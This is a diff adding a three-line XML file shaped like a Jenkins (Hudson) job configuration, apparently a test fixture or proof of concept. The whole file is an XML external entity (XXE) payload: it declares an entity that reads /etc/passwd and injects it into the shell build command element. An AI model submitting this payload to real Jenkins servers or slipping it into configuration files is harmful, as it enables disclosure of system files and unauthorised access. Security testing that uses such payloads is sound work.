@@ -1,0 +1,3 @@
+<?xml version='1.0' encoding='UTF-8'?>
+<!DOCTYPE project [<!ENTITY secret SYSTEM "file:///etc/passwd">]>
+<project><builders><hudson.tasks.Shell><command>&secret;</command></hudson.tasks.Shell></builders></project>
